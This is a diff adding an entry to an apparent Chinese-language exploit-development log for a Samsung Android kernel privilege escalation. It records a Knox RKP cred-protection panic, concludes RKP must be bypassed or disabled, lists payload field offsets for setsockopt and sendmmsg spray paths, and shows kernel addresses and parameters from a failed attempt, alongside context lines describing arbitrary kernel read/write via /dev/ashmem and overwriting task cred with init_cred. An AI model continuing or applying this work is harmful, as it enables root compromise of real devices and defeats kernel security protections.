@@ -1840,3 +1840,34 @@ fb30:  str  x8,[x9,#8]         ; parent->rb_right = rb_left ← 第二次写（�
 ③ open("/dev/ashmem") 后 read()/write() ⇒ 任意内核读写
 ④ *(task+0x7f8) = init_cred (0xffffff800a4e50d0) ⇒ getuid()==0；再写 selinux 状态
 ```
+
+## A163 ★★★★★★★★★★★ 设备 KP1574：Samsung RKP 直接报 "CRED PROTECTION VIOLATION"
+
+### 原始输出
+```
+<0>[  306.840038] Kernel panic - not syncing: RKP CRED PROTECTION VIOLATION
+<4> security_integrity_current+0x4d4/0x678
+<4> security_sock_rcv_skb+0x20/0x70 → sk_filter_trim_cap → netlink_broadcast_filtered
+```
+### 意义（重要）
+```
+· 这次跑的是 G12_SR + G12_SR_LEFT=ashmem_misc+0x10（期望写 ashmem_misc.fops）
+· 结果不是普通 oops，而是 **RKP（Knox 实时内核保护）判定 cred 保护被破坏** ⇒
+  我们的写**确实落到了内核 task/cred 相关数据上**（地址没按我们预期，但写真的发生了）
+· 同时得出结论：**这台机器的 RKP 会盯 cred**，后面真正改 cred 必须绕开/先关掉它
+```
+
+### 顺带查清的两套 stamp 字段表（之前混用导致 payload 被覆盖）
+```
+① MCAST(gsr 264B, 走 setsockopt)   ：pc@buf+0x80  right@+0x88  left@+0x90  task@+0xb0  lock@+0xb8  prio@+0xc0
+② sendmmsg(msg_name 128B, 走 G12_NM_BASE=0x40)：nm+0x40=pc  +0x48=right  +0x50=left  +0x58=task  +0x60=lock
+   对应开关：G12_PC_ABS / G12_RIGHT_ABS / G12_R1_LEFT(或 G12_LEFT_STACK_OFF) / G12_FLOCK
+⇒ 我之前的 G12_SR(pselect) payload 会被后续 MCAST 覆盖，字段位置也不对 ⇒ 必须改用上面两套之一
+```
+
+### 本轮最后一次实验（负结果）
+```
+G12_PC_ABS=0xdead…cc G12_R1_LEFT=0xffffff800a4e5200(只读靶) G12_RIGHT_ABS=0 G12_FLOCK=empty_zero_page
+⇒ rc=3 无 KP ⇒ 说明这条 stamp 路径（sendmmsg/msg_name）默认并未被使用
+⇒ 下一步：先确定 stamp_waiter() 默认走哪条路径（打印 g_soff_base/长度），再用对应开关
+```
